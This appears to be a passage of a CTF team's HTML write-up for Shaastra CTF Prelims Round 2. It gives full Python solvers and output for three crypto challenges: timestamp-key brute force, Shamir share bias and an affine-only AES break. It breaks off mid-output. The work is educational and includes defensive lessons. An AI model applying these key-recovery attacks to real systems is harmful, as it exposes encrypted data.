@@ -1,0 +1,2379 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Bit By Bit — Shaastra CTF Prelims Round 2 — Final Writeup</title>
+<style>
+  @page { size: A4; margin: 17mm 15mm 17mm 15mm; }
+  * { box-sizing: border-box; }
+  body { font-family: "Segoe UI", Arial, sans-serif; color: #17202a; line-height: 1.48; font-size: 10.5pt; margin: 0; }
+  h1, h2, h3, h4 { font-family: "Segoe UI Semibold", "Segoe UI", Arial, sans-serif; color: #0b3d5c; line-height: 1.22; }
+  h1 { font-size: 25pt; margin: 0 0 8pt; }
+  h2 { font-size: 17pt; margin: 20pt 0 8pt; padding-bottom: 4pt; border-bottom: 2px solid #2f7da1; page-break-after: avoid; }
+  h3 { font-size: 13pt; margin: 14pt 0 5pt; page-break-after: avoid; }
+  h4 { font-size: 11pt; margin: 10pt 0 4pt; page-break-after: avoid; }
+  p { margin: 4pt 0; }
+  ul, ol { margin: 4pt 0 6pt 18pt; padding: 0; }
+  li { margin: 2pt 0; }
+  code { font-family: Consolas, "Courier New", monospace; background: #eef4f8; padding: 1px 4px; border-radius: 3px; font-size: 9.3pt; word-break: break-word; }
+  pre { background: #0f1c26; color: #e8f1f5; padding: 9pt 11pt; border-radius: 5px; overflow-x: hidden; white-space: pre-wrap; word-break: break-word; font-size: 8.7pt; line-height: 1.35; page-break-inside: avoid; }
+  pre code { background: transparent; color: inherit; padding: 0; font-size: 8.7pt; }
+  blockquote { margin: 7pt 0; padding: 6pt 10pt; border-left: 4px solid #2f7da1; background: #f3f8fb; color: #334; }
+  table { border-collapse: collapse; width: 100%; margin: 7pt 0 10pt; font-size: 9.2pt; }
+  th, td { border: 1px solid #b9ccd8; padding: 4pt 6pt; text-align: left; vertical-align: top; }
+  th { background: #e5f0f6; color: #0b3d5c; }
+  .cover { height: 247mm; display: flex; flex-direction: column; justify-content: center; text-align: center; page-break-after: always; }
+  .cover .kicker { letter-spacing: 2px; text-transform: uppercase; color: #2f7da1; font-weight: 700; font-size: 11pt; }
+  .cover .team { font-size: 36pt; font-weight: 800; color: #0b3d5c; margin: 8pt 0 2pt; }
+  .cover .sub { font-size: 15pt; color: #345; margin-bottom: 18pt; }
+  .cover .members { font-size: 15pt; font-weight: 600; margin: 6pt 0; }
+  .cover .result { display: inline-block; margin: 16pt auto; padding: 9pt 18pt; background: #0b3d5c; color: white; border-radius: 8px; font-size: 14pt; font-weight: 700; }
+  .cover .meta { color: #567; font-size: 10.5pt; margin-top: 8pt; }
+  .toc { background: #f3f8fb; border: 1px solid #c6dbe6; border-radius: 6px; padding: 10pt 16pt; }
+  .toc ol { columns: 2; column-gap: 28pt; }
+  .part { page-break-before: always; }
+  .part-banner { background: #0b3d5c; color: white; padding: 16pt 18pt; border-radius: 8px; margin-bottom: 12pt; }
+  .part-banner h1 { color: white; margin: 0; font-size: 22pt; }
+  .part-banner p { margin: 4pt 0 0; color: #d7ecf6; }
+  .challenge { margin-bottom: 8pt; }
+  .challenge h2 { page-break-before: auto; }
+  .tag { display: inline-block; font-size: 8pt; font-weight: 700; text-transform: uppercase; letter-spacing: 0.7px; background: #e1eff7; color: #0b5b7a; border: 1px solid #a9cfe0; border-radius: 10px; padding: 1px 7px; vertical-align: middle; }
+  .callout { background: #fff8e8; border: 1px solid #e9cf91; border-radius: 6px; padding: 8pt 11pt; margin: 8pt 0; }
+  .links a { color: #0b5b7a; text-decoration: none; word-break: break-all; }
+  .small { font-size: 9pt; color: #556; }
+  .avoid-break { page-break-inside: avoid; }
+  .page-break { page-break-before: always; }
+</style>
+</head>
+<body>
+
+<div class="cover">
+  <div class="kicker">Shaastra CTF · Prelims Round 2 · 18 December 2026</div>
+  <div class="team">Bit By Bit</div>
+  <div class="sub">Final Combined Writeup &amp; AI-Assisted Solve Log</div>
+  <div class="members">Benedict Chacko Mathew &nbsp;·&nbsp; George Raju</div>
+  <div class="result">16 / 16 challenges solved</div>
+  <div class="meta">Crypto · Misc · Pwn · Web · OSINT</div>
+  <div class="meta">This document contains both team members' separate first-person sections, the tools used, the reasoning behind each choice, the solve cycles, dead ends and defensive lessons.</div>
+</div>
+
+<h1>Team Overview</h1>
+<p><strong>Team:</strong> Bit By Bit &nbsp;|&nbsp; <strong>Members:</strong> Benedict Chacko Mathew, George Raju<br>
+<strong>Event:</strong> Shaastra CTF Prelims Round 2 — 18 December 2026<br>
+<strong>Result:</strong> 16/16 challenges solved (crypto 3/3, misc 3/3, pwn 2/2, web 4/4, osint 4/4).</p>
+
+<div class="toc">
+<strong>Contents</strong>
+<ol>
+  <li>How we worked — the solve cycle</li>
+  <li>Part 1 — Benedict Chacko Mathew (9 challenges)</li>
+  <li>Part 2 — George Raju (7 challenges)</li>
+  <li>All 16 flags</li>
+  <li>Submission links (AI chats, GitHub, PDF)</li>
+</ol>
+</div>
+
+<h2>How we worked — the solve cycle</h2>
+<p>We treated every challenge as an evidence problem rather than a guessing game. The cycle we kept coming back to was:</p>
+<ol>
+  <li><strong>Understand the artifact</strong> — read the provided source, inspect file headers, map the protocol or API, and list what the challenge actually gives us.</li>
+  <li><strong>Form one specific hypothesis</strong> — tie it to an observed input, file, field or state transition. We wrote down what result would disprove it.</li>
+  <li><strong>Run a minimal probe</strong> — a single request, one local run, one file inspection. We avoided broad scanning and kept the challenge infrastructure clean.</li>
+  <li><strong>Instrument or measure when black-box probing hides the state</strong> — for example, logging Befunge <code>g</code>/<code>p</code>/<code>~</code> events for Torsion, or solving the xorshift128+ state for Laggy Tetris.</li>
+  <li><strong>Automate the recovery or search</strong> — small Python scripts for timestamp search, GF(256) linear algebra, GF(2) matrix inversion, BFS mapping and Tetris planning.</li>
+  <li><strong>Verify locally and against the challenge service</strong> — a flag is only accepted after the unmodified local checker or the live service agrees.</li>
+  <li><strong>Record the flag and the defensive lesson</strong> — every solve ends with what would have prevented it in a real system.</li>
+</ol>
+
+<table>
+<tr><th>Tool / Technique</th><th>Used for</th><th>Why we chose it</th></tr>
+<tr><td>Python 3 (stdlib)</td><td>All solvers, sockets, parsing, scripting</td><td>Fast to write, easy to verify, runs everywhere</td></tr>
+<tr><td>WSL Ubuntu</td><td>Linux ELF binaries and debugfs</td><td>The challenge binaries are Linux x86-64; WSL gave us a native ELF environment on Windows</td></tr>
+<tr><td><code>file</code>, <code>strings</code>, <code>readelf</code>, <code>nm</code>, <code>objdump</code></td><td>Bananino, ERROR 404!, DYnasty, disk triage</td><td>Quick static triage before deeper reversing or exploitation</td></tr>
+<tr><td>PyCryptodome</td><td>Time Capsule, Quorum, Constant Time</td><td>AES-CBC/ECB/GCM and PKCS#7 padding without writing crypto primitives</td></tr>
+<tr><td>z3 (BitVec)</td><td>Laggy Tetris RNG recovery</td><td>Bit-vector constraints express xorshift128+ cleanly and solve in ~2 seconds</td></tr>
+<tr><td>TCP sockets / Python <code>socket</code></td><td>Maze_puzzle, DYnasty, ERROR 404!</td><td>Scripted exploration and reproducible challenge interaction</td></tr>
+<tr><td>Git / GitHub CLI (<code>gh api</code>)</td><td>Git World, Judgment Day</td><td>Read-only history and PR inspection without touching real users</td></tr>
+<tr><td><code>debugfs</code>, <code>pillow-heif</code>, base64</td><td>Scan Mania</td><td>Read-only ext4 extraction and HEIC/metadata inspection</td></tr>
+<tr><td>Browser DevTools / <code>curl</code></td><td>Web challenges</td><td>See requests, headers and responses directly; reproduce with one command</td></tr>
+</table>
+
+<div class="part">
+<div class="part-banner">
+  <h1>Part 1 — Benedict Chacko Mathew</h1>
+  <p>Crypto · Misc · Pwn · Web (Laggy Tetris) — 9 challenges</p>
+</div>
+<p>My half of the event focused on the crypto, misc, pwn and the Laggy Tetris challenge. I started with the source files and static inspection, then built small Python probes. When a challenge hid its state (Torsion's self-modifying Befunge program, Laggy Tetris's RNG, Maze_puzzle's live graph), I instrumented or automated the measurement rather than guessing. The sections below are written in first person and include the exact tools, reasoning, dead ends and lessons.</p>
+
+    <section class="challenge">
+      <h2>1. crypto / Time Capsule <span class="tag">crypto</span></h2>
+      <blockquote>
+<p><strong>Event:</strong> Shaastra CTF Prelims Round 2<br>
+<strong>Date solved:</strong> 18 December 2026<br>
+<strong>Challenge:</strong> crypto / Time Capsule (50 pts)<br>
+<strong>Files:</strong> <code>capsule.py</code>, <code>capsule.bin</code>, <code>note.txt</code><br>
+<strong>Flag:</strong> <code>Shaastra{time.is.not.a.secret.key.2b9f}</code></p>
+</blockquote>
+<h2>Challenge description (as given)</h2>
+<blockquote>
+<p>Arjun built a time-capsule app that needs no password: "the key is the moment you seal it". He sealed a message for his future self and left a note on his desk. Open it ten years early.</p>
+<p>Flag format: <code>Shaastra{...}</code> (case-sensitive)</p>
+</blockquote>
+<h2>Step 1 - Read the sealing code</h2>
+<p><code>capsule.py</code> derives the AES-128-CBC key from the current millisecond timestamp:</p>
+<pre><code class="language-python">moment = time.time_ns() // 1_000_000          # Unix time in milliseconds
+key = hashlib.sha256(str(moment).encode()).digest()[:16]
+iv = os.urandom(16)
+ct = AES.new(key, AES.MODE_CBC, iv).encrypt(pad(message, 16))
+open(out, &quot;wb&quot;).write(iv + ct)
+</code></pre>
+<p>The ciphertext is <code>iv || ciphertext</code>, with the IV in the first 16 bytes.</p>
+<h2>Step 2 - Bound the search window</h2>
+<p><code>note.txt</code> says the capsule was sealed on <strong>28 Nov 2026 at 11:47 PM</strong> in Chennai (IST, UTC+5:30):</p>
+<pre><code class="language-text">Sealed the capsule backstage right after the Shaastra closing ceremony -
+28 Nov 2026, the clock on my phone said 11:47 PM. Not opening it till 2036!
+                                                            - Arjun, Chennai
+</code></pre>
+<p>That gives only a one-minute window = 60,000 candidate milliseconds.</p>
+<h2>Step 3 - Search timestamps and verify padding</h2>
+<pre><code class="language-python">import hashlib
+from datetime import datetime, timezone, timedelta
+from Crypto.Cipher import AES
+from Crypto.Util.Padding import unpad
+
+raw = open(&quot;capsule.bin&quot;, &quot;rb&quot;).read()
+iv, ct = raw[:16], raw[16:]
+
+ist = timezone(timedelta(hours=5, minutes=30))
+start_ms = int(datetime(2026, 11, 28, 23, 47, 0, tzinfo=ist).timestamp() * 1000)
+
+for moment in range(start_ms, start_ms + 60_000):
+    key = hashlib.sha256(str(moment).encode()).digest()[:16]
+    pt = AES.new(key, AES.MODE_CBC, iv).decrypt(ct)
+    try:
+        pt = unpad(pt, 16)
+    except ValueError:
+        continue
+    if b&quot;Shaastra{&quot; in pt:
+        print(&quot;moment:&quot;, moment)
+        print(pt.decode())
+        break
+</code></pre>
+<p>The matching timestamp was <code>1795889870721</code> = <strong>2026-11-28 23:47:50.721 IST</strong>.</p>
+<h2>Result</h2>
+<pre><code class="language-text">Dear future me,
+if you are reading this, the capsule worked. the code to claim the prize is
+Shaastra{time.is.not.a.secret.key.2b9f}
+- A
+</code></pre>
+<h2>Lesson</h2>
+<p>Hashing a predictable value with SHA-256 does not add entropy. The key space collapsed from 2^128 to 60,000 candidates. Use <code>secrets.token_bytes(16)</code> or <code>os.urandom(16)</code> for encryption keys; if a password must be used, use a slow KDF (Argon2id/scrypt) with a random salt.</p>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>2. crypto / Quorum <span class="tag">crypto</span></h2>
+      <h2>Challenge description (as given)</h2>
+<blockquote>
+<p>The prize vault key is split between five custodians. Any three of them can
+open the vault; two on their own should learn nothing. To be extra careful,
+the shares are dealt again every hour. Meera and Kabir kept every share they
+were ever given, and nobody else is willing to help. Open the vault anyway.</p>
+<p>Flag format: <code>Shaastra{...}</code> (case-sensitive)</p>
+</blockquote>
+<h2>Step 1 — Unpack and inventory</h2>
+<pre><code class="language-bash">cd /mnt/c/Users/bened/Downloads/IIT-CTF/challenge
+unzip -l c3_quorum.zip
+mkdir -p /tmp/quorum &amp;&amp; unzip -o c3_quorum.zip -d /tmp/quorum
+cd /tmp/quorum
+ls -l
+head -5 shares_meera.csv
+head -5 shares_kabir.csv
+wc -l shares_meera.csv shares_kabir.csv
+xxd vault.enc | head
+</code></pre>
+<pre><code class="language-text">Archive:  c3_quorum.zip
+     2767  quorum.py
+    76666  shares_meera.csv
+    76666  shares_kabir.csv
+      140  vault.enc
+hour,x,share
+1,2,9080b43ca7cef5fb0410ee543d1e8b2dde38fbcb3ffadf42c1a15d51862f88a6
+2,2,965810940a8c9152905b972ef3842d3b40c9c1d7e49f78abb0d696e36664c7a3
+...
+hour,x,share
+1,5,600ab71485fdc2f63cffa8fc500df2bea36e9a00ca6dd7f7c12dd4c7a094850c
+2,5,4f0de75a10497d929ebb612742d20c54ab56bcfdf76bb3fdccd6d380c602cf1f
+...
+</code></pre>
+<p>Key facts:</p>
+<ul>
+<li>Meera is custodian <strong><code>x=2</code></strong>, Kabir is custodian <strong><code>x=5</code></strong> — in <em>every</em> row.</li>
+<li>Each CSV has <strong>1080 hourly shares</strong> (<code>hour</code> 1..1080), each share is a
+  <strong>32-byte hex string</strong> (64 hex chars) — one byte per vault-key byte.</li>
+<li><code>vault.enc</code> is 140 bytes = <code>nonce(12) || tag(16) || ciphertext(112)</code> for
+  AES-256-GCM (see <code>seal()</code>/<code>unseal()</code> in <code>quorum.py</code>), so the recovered
+  32-byte vault key must pass the GCM tag check — a built-in verifier.</li>
+</ul>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>15_quorum_zip_contents.png</code> — <code>unzip -l c3_quorum.zip</code> listing the 4 files,
+  plus <code>ls -l</code> after extraction.</li>
+<li><code>16_quorum_shares_csv.png</code> — <code>head -5</code> of both CSVs (Meera <code>x=2</code>, Kabir <code>x=5</code>)
+  and the <code>wc -l</code> output (1081 lines incl. header = 1080 hours each).</li>
+</ul>
+<h2>Step 2 — Read <code>quorum.py</code>: Shamir 3-of-5, re-dealt hourly</h2>
+<pre><code class="language-bash">cat quorum.py
+</code></pre>
+<p>What matters:</p>
+<pre><code class="language-python">THRESHOLD = 3
+CUSTODIANS = (1, 2, 3, 4, 5)
+# ...
+def deal(key: bytes):
+    &quot;&quot;&quot;Split the key with fresh randomness. Returns {custodian: share}.&quot;&quot;&quot;
+    shares = {x: bytearray() for x in CUSTODIANS}
+    for byte in key:
+        coeffs = [byte] + [1 + secrets.randbelow(255) for _ in range(THRESHOLD - 1)]
+        for x in CUSTODIANS:
+            shares[x].append(poly_eval(coeffs, x))
+    return {x: bytes(s) for x, s in shares.items()}
+</code></pre>
+<p>Per key byte, per hour <code>h</code>, in GF(2⁸) with the AES polynomial <code>0x11b</code>
+(addition = XOR):</p>
+<pre><code class="language-text">f_h(x) = K ⊕ a_h·x ⊕ b_h·x²,        f_h(0) = K  (the vault-key byte)
+</code></pre>
+<p>Changelog in the file header:</p>
+<pre><code class="language-text">1.1  shares are dealt again every hour ... The vault key itself stays the same.
+1.2  fix from the audit: some deals could be opened with fewer than three
+     shares. Every deal now really needs three.
+</code></pre>
+<p>That "fix" is the vulnerability. Normal Shamir security ("two shares learn
+nothing") needs <code>a_h, b_h</code> uniform over <strong>all</strong> of GF(2⁸) — including <code>0</code>.
+But <code>deal()</code> deliberately generates:</p>
+<pre><code class="language-python">1 + secrets.randbelow(255)   # uniform over 1..255  -&gt;  a_h ≠ 0 and b_h ≠ 0, always
+</code></pre>
+<p>Forcing the coefficients to be non-zero prevents a degree-drop (which would
+let &lt;3 shares open a deal), but it also <em>biases</em> every hourly deal: most
+candidate key bytes become <strong>provably impossible</strong> once you have many hours.</p>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>17_quorum_deal_nonzero.png</code> — <code>quorum.py</code> zoomed on <code>deal()</code>, highlighting
+  <code>coeffs = [byte] + [1 + secrets.randbelow(255) ...]</code> and the 1.1/1.2 changelog.</li>
+</ul>
+<h2>Step 3 — The math: two shares + "a,b ≠ 0" excludes 2 key values per hour</h2>
+<p>Meera (<code>x=2</code>) and Kabir (<code>x=5</code>) for one hour, one byte position <code>j</code>:</p>
+<pre><code class="language-text">y2 = K ⊕ a·2 ⊕ b·(2²)        2² = 4  in GF(2⁸)
+y5 = K ⊕ a·5 ⊕ b·(5²)        5² = 17 in GF(2⁸)   (5 = x²+1, squared = x⁴+1 = 17)
+</code></pre>
+<p>XOR the two equations to eliminate <code>K</code>:</p>
+<pre><code class="language-text">y2 ⊕ y5 = a·(2⊕5) ⊕ b·(4⊕17) = a·7 ⊕ b·21
+</code></pre>
+<p>Now ask: <em>for which candidate <code>K</code> could this hour's pair (y2, y5) have come
+from a legal deal (<code>a≠0, b≠0</code>)?</em> Solving the 2×2 system for a candidate <code>K</code>
+gives unique <code>(a, b)</code>. Exactly one candidate <code>K</code> would force <code>a = 0</code>, and
+exactly one would force <code>b = 0</code>. Both are impossible under <code>deal()</code>, so both
+can be <strong>discarded</strong>:</p>
+<pre><code class="language-text">If b were 0:  a = (y2⊕y5)/7,        K_b0 = y2 ⊕ a·2     -&gt; impossible K
+If a were 0:  b = (y2⊕y5)/21,       K_a0 = y2 ⊕ b·4     -&gt; impossible K
+</code></pre>
+<p>(<code>/</code> is GF division: <code>mul(a, inv(b))</code>, using <code>gmul</code>/<code>ginv</code> from <code>quorum.py</code>.)</p>
+<p>One hour alone barely helps (254 of 256 candidates survive) — and a <em>single</em>
+hour gives Meera+Kabir nothing, as advertised. But they kept <strong>1080 independent
+hours</strong> for the <em>same</em> <code>K</code>, so intersect the exclusions hour after hour,
+byte position by byte position:</p>
+<pre><code class="language-text">expected wrong survivors per byte ≈ 255 · (254/256)^1080 ≈ 0.055
+</code></pre>
+<p>so the true byte is the unique survivor with overwhelming probability — and
+the AES-GCM tag on <code>vault.enc</code> then <em>proves</em> the recovered key is right.</p>
+<h2>Step 4 — Solver (<code>solve_quorum.py</code>, save it next to <code>quorum.py</code>)</h2>
+<p>Prerequisite (the challenge's own <code>quorum.py</code> needs it):</p>
+<pre><code class="language-bash">pip install pycryptodome
+</code></pre>
+<pre><code class="language-python">#!/usr/bin/env python3
+&quot;&quot;&quot;Quorum (3-of-5 Shamir) solve.
+
+Meera (x=2) and Kabir (x=5) kept a share from every hourly re-deal.
+Each hour uses fresh coefficients a, b for every key byte, but deal()
+forces a, b != 0. For one hour that excludes exactly two candidate
+key-byte values: the K that would need a == 0, and the K that would
+need b == 0. Intersecting over 1080 hours leaves only the true byte.
+&quot;&quot;&quot;
+import csv
+import pathlib
+import sys
+
+sys.path.insert(0, str(pathlib.Path(__file__).parent))
+from quorum import ginv, gmul, unseal
+
+BASE = pathlib.Path(__file__).parent
+
+def load(name):
+    rows = {}
+    with open(BASE / name, newline=&quot;&quot;) as f:
+        for row in csv.DictReader(f):
+            rows[int(row[&quot;hour&quot;])] = (int(row[&quot;x&quot;]), bytes.fromhex(row[&quot;share&quot;]))
+    return rows
+
+meera = load(&quot;shares_meera.csv&quot;)   # x = 2
+kabir = load(&quot;shares_kabir.csv&quot;)   # x = 5
+assert set(meera) == set(kabir)
+assert all(x == 2 for x, _ in meera.values())
+assert all(x == 5 for x, _ in kabir.values())
+hours = sorted(meera)
+print(f&quot;hours {hours[0]}..{hours[-1]} count={len(hours)} share_len={len(meera[hours[0]][1])}&quot;)
+
+def gf_div(a, b):
+    return gmul(a, ginv(b))
+
+# In GF(2^8) / 0x11b: 2^2 = 4 and 5^2 = 17
+assert gmul(2, 2) == 4 and gmul(5, 5) == 17
+
+candidates = [set(range(256)) for _ in range(32)]  # one set per vault-key byte
+
+for h in hours:
+    y2s = meera[h][1]
+    y5s = kabir[h][1]
+    for j in range(32):
+        y2, y5 = y2s[j], y5s[j]
+        d = y2 ^ y5
+        # K that would force b == 0:  a = d/(2^5), then K = y2 ^ a*2
+        k_if_b0 = y2 ^ gmul(gf_div(d, 2 ^ 5), 2)
+        # K that would force a == 0:  b = d/((2^2)^(5^2)), then K = y2 ^ b*(2^2)
+        k_if_a0 = y2 ^ gmul(gf_div(d, 4 ^ 17), 4)
+        candidates[j].discard(k_if_b0)
+        candidates[j].discard(k_if_a0)
+    if h in (1, 10, 100, 500, 1080):
+        sizes = [len(c) for c in candidates]
+        print(f&quot;after hour {h:4d}: min={min(sizes)} max={max(sizes)} avg={sum(sizes)/len(sizes):.2f}&quot;)
+
+print(&quot;final candidate counts:&quot;, [len(c) for c in candidates])
+assert all(len(c) == 1 for c in candidates)
+key = bytes(next(iter(c)) for c in candidates)
+print(&quot;vault key:&quot;, key.hex())
+print(unseal((BASE / &quot;vault.enc&quot;).read_bytes(), key).decode())
+</code></pre>
+<p>Run it from the extracted folder:</p>
+<pre><code class="language-bash">python3 solve_quorum.py
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">hours 1..1080 count=1080 share_len=32
+after hour    1: min=254 max=255 avg=254.03
+after hour   10: min=236 max=241 avg=236.84
+after hour  100: min=107 max=126 avg=117.78
+after hour  500: min=2 max=10 avg=6.22
+after hour 1080: min=1 max=1 avg=1.00
+final candidate counts: [1, 1, 1, ... , 1]        # all 32 bytes unique
+vault key: 26974403911edd1dd5a2bbbe529716838a31412a8ecc058df622e15d4d327a23
+PRIZE VAULT // release code
+code: Shaastra{never.zero.is.never.random.c58e}
+Change the code after the ceremony.
+</code></pre>
+<p><code>unseal()</code> is AES-GCM <code>decrypt_and_verify</code>, so a wrong key raises <code>ValueError</code>
+— a clean tag check here cryptographically confirms the recovered key/flag.</p>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>18_quorum_solver_output.png</code> — full terminal run of <code>python3 solve_quorum.py</code>
+  (candidate-shrinkage lines + recovered key + vault plaintext with the flag).</li>
+</ul>
+<h2>Dead ends / gotchas</h2>
+<ul>
+<li><strong><code>quorum.py open</code> needs 3 shares from the <em>same</em> hour</strong> — Meera+Kabir only
+  ever give 2 per hour, so the provided CLI can never open the vault directly.
+  That is precisely the "two should learn nothing" design being bypassed.</li>
+<li>Mixing shares across hours as if they were one deal (e.g. Meera hour 1 +
+  Kabir hour 2 + a guessed third share): meaningless — each hour has fresh
+  <code>a_h, b_h</code>, only <code>K</code> carries over.</li>
+<li>Treating <code>a, b</code> as uniform over GF(2⁸): then the intersection below would be
+  wrong to exclude anything. The whole attack rests on reading <code>deal()</code> and
+  noticing <code>1 + secrets.randbelow(255)</code> <em>excludes zero</em>.</li>
+<li>Square in GF(2⁸): <code>5² = 17</code>, not <code>25</code> — integer arithmetic does not apply;
+  always use the file's <code>gmul()</code> (AES polynomial <code>0x11b</code>).</li>
+<li>PyCryptodome missing (<code>ModuleNotFoundError: No module named 'Crypto'</code>):
+  <code>pip install pycryptodome</code> fixes it; the GF/candidate math itself is stdlib-only.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{never.zero.is.never.random.c58e}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>3. crypto / Constant Time <span class="tag">crypto</span></h2>
+      <h2>Challenge description (as given)</h2>
+<blockquote>
+<p>After a cache-timing audit, an engineer rewrote AES so the S-box is computed
+with bit operations instead of a lookup table. They also removed "the slow
+part". The team encrypted a public memo and the prize-vault code with the new
+library and the same key. The key is gone, but the files are not.</p>
+<p>Flag format: <code>Shaastra{...}</code> (case-sensitive)</p>
+</blockquote>
+<h2>Step 1 — Unpack and inventory</h2>
+<pre><code class="language-bash">unzip -l c2_constant_time.zip
+mkdir -p /tmp/ct &amp;&amp; unzip -o c2_constant_time.zip -d /tmp/ct
+cd /tmp/ct
+ls -l
+cat memo.txt
+xxd memo.txt.enc | head
+xxd vault.txt.enc | head
+</code></pre>
+<pre><code class="language-text"> ctaes.py       (3426 bytes)  -- the broken AES library
+ memo.txt       (172 bytes)   -- known plaintext
+ memo.txt.enc   (176 bytes)   -- same key, ECB + PKCS#7 (11 blocks)
+ vault.txt.enc  (112 bytes)   -- target ciphertext (7 blocks)
+</code></pre>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>19_ct_zip_contents.png</code> — <code>unzip -l</code> output + <code>ls -l</code> showing all 4 files.</li>
+<li><code>20_ct_memo.png</code> — <code>cat memo.txt</code> (the known plaintext).</li>
+</ul>
+<h2>Step 2 — Read <code>ctaes.py</code>: the inversion is gone</h2>
+<pre><code class="language-python"># Changelog (from the commit message):
+#   ... I dropped the GF(2^8) inversion step too - it was the slow part, and the
+#   affine transform alone already scrambles the bits nicely. Everything else
+#   is textbook AES-128.
+
+def sbox(x):
+    # AES affine transform: b ^ rotl(b,1) ^ rotl(b,2) ^ rotl(b,3) ^ rotl(b,4) ^ 0x63
+    return x ^ rotl8(x, 1) ^ rotl8(x, 2) ^ rotl8(x, 3) ^ rotl8(x, 4) ^ 0x63
+</code></pre>
+<p>Real AES S-box = <code>Affine(Inverse(x))</code> in GF(2⁸). The inverse is the <strong>only
+nonlinear</strong> step. Here it is removed, leaving:</p>
+<pre><code class="language-text">S(x) = L(x) XOR 0x63,   L = affine map above (GF(2)-linear, bijective)
+</code></pre>
+<p>Everything else in the file is textbook AES-128 (ShiftRows, MixColumns,
+AddRoundKey, SubWord key expansion — ShiftRows/MixColumns/AddRoundKey are
+GF(2)-linear, and SubWord now also uses this affine S-box). Therefore the
+whole cipher, for any fixed key <code>K</code>, is an <strong>affine map over GF(2)</strong>:</p>
+<pre><code class="language-text">E_K(P) = M(P) XOR C_K,   C_K = E_K(0),   M = 128x128 GF(2) matrix, key-independent
+</code></pre>
+<p>Sanity check (worth running — takes seconds):</p>
+<pre><code class="language-python">import ctaes, os
+def enc(b, k): return ctaes.encrypt_block(b, ctaes.expand_key(k))
+a, b, c = os.urandom(16), os.urandom(16), os.urandom(16)
+k = os.urandom(16)
+lhs = bytes(x ^ y ^ z for x, y, z in zip(enc(a, k), enc(b, k), enc(c, k)))
+rhs = enc(bytes(x ^ y ^ z for x, y, z in zip(a, b, c)), k)
+assert lhs == rhs   # affine: E(a)^E(b)^E(c) == E(a^b^c), for every key
+</code></pre>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>21_ct_sbox_changelog.png</code> — <code>ctaes.py</code> header + <code>sbox()</code> showing only the
+  affine transform (no <code>ginv</code>/inverse step).</li>
+</ul>
+<h2>Step 3 — Standard known-plaintext affine attack</h2>
+<ol>
+<li><strong>Measure <code>M</code></strong> with a dummy key: for each of the 128 basis blocks <code>e_p</code>,
+   <code>M(e_p) = E_dummy(e_p) XOR E_dummy(0)</code>.</li>
+<li><strong>Recover <code>C_K</code></strong> from the memo: <code>C_K = M(P_i) XOR C_i</code> for every memo block
+   <code>i</code> — all 11 blocks must agree (a built-in consistency check).</li>
+<li><strong>Invert <code>M</code></strong> once with a GF(2) basis over (output, input) pairs.</li>
+<li><strong>Decrypt the vault</strong>: <code>Q = M^{-1}(V XOR C_K)</code>, strip PKCS#7 padding.</li>
+</ol>
+<p><code>solve_constant_time.py</code> (save it next to <code>ctaes.py</code>; pure stdlib):</p>
+<pre><code class="language-python">#!/usr/bin/env python3
+import pathlib
+import ctaes  # provided challenge module, same folder as this script
+
+BASE = pathlib.Path(__file__).parent
+memo_pt_raw = (BASE / &quot;memo.txt&quot;).read_bytes()
+memo_ct = (BASE / &quot;memo.txt.enc&quot;).read_bytes()
+vault_ct = (BASE / &quot;vault.txt.enc&quot;).read_bytes()
+
+# PKCS#7-pad the memo exactly like ctaes.encrypt_ecb()
+n = 16 - len(memo_pt_raw) % 16
+memo_pt = memo_pt_raw + bytes([n]) * n
+assert len(memo_pt) == len(memo_ct) and len(memo_pt) % 16 == 0
+
+
+def enc_block(block: bytes, rk) -&gt; int:
+    return int.from_bytes(ctaes.encrypt_block(block, rk), &quot;big&quot;)
+
+
+# --- 1. Linear part M, measured with a dummy all-zero key ---
+dummy_rk = ctaes.expand_key(bytes(16))
+e0 = enc_block(bytes(16), dummy_rk)  # C_dummy, because M(0) = 0
+columns = []  # columns[p] = M(e_p)
+for p in range(128):
+    basis = (1 &lt;&lt; p).to_bytes(16, &quot;big&quot;)
+    columns.append(enc_block(basis, dummy_rk) ^ e0)
+
+
+def apply_m(v: int) -&gt; int:
+    r, p = 0, 0
+    while v:
+        if v &amp; 1:
+            r ^= columns[p]
+        v &gt;&gt;= 1
+        p += 1
+    return r
+
+
+# --- 2. Invert M with a GF(2) linear basis over (output, input) pairs ---
+basis_for_pivot = {}
+for p in range(128):
+    out, inp = columns[p], (1 &lt;&lt; p)
+    while out:
+        piv = out.bit_length() - 1
+        if piv in basis_for_pivot:
+            bout, binp = basis_for_pivot[piv]
+            out ^= bout
+            inp ^= binp
+        else:
+            basis_for_pivot[piv] = (out, inp)
+            break
+assert len(basis_for_pivot) == 128  # M is invertible
+
+
+def solve_m(y: int) -&gt; int:
+    x = 0
+    while y:
+        piv = y.bit_length() - 1
+        bout, binp = basis_for_pivot[piv]
+        y ^= bout
+        x ^= binp
+    return x
+
+
+assert solve_m(apply_m(0x0123456789ABCDEF0123456789ABCDEF)) == 0x0123456789ABCDEF0123456789ABCDEF
+
+# --- 3. Real key's constant C_real from the known memo (all blocks must agree) ---
+consts = set()
+for i in range(0, len(memo_pt), 16):
+    p_int = int.from_bytes(memo_pt[i:i + 16], &quot;big&quot;)
+    c_int = int.from_bytes(memo_ct[i:i + 16], &quot;big&quot;)
+    consts.add(apply_m(p_int) ^ c_int)
+print(&quot;distinct C_real values from memo blocks:&quot;, len(consts))
+assert len(consts) == 1
+c_real = next(iter(consts))
+
+# --- 4. Decrypt the vault: Q = M^{-1}(V ^ C_real), then strip PKCS#7 ---
+out = b&quot;&quot;
+for i in range(0, len(vault_ct), 16):
+    v_int = int.from_bytes(vault_ct[i:i + 16], &quot;big&quot;)
+    out += solve_m(v_int ^ c_real).to_bytes(16, &quot;big&quot;)
+out = out[:-out[-1]]
+print(out.decode())
+</code></pre>
+<pre><code class="language-bash">python3 solve_constant_time.py
+</code></pre>
+<pre><code class="language-text">distinct C_real values from memo blocks: 1
+PRIVATE // prize vault release code
